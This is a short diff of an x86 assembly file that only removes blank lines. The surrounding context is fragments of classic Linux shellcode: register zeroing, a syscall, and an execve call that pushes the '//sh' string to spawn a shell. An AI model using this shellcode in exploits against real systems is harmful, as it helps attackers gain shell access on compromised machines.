@@ -6,7 +6,6 @@ section .text
       xor ebx, ebx
       xor ecx, ecx
       int 0x80
-
       xor eax, eax
       push eax
       push 0x68732f2f
@@ -18,5 +17,3 @@ section .text
       xor edx, edx
       mov al, 0xb
       int 0x80
-
-  
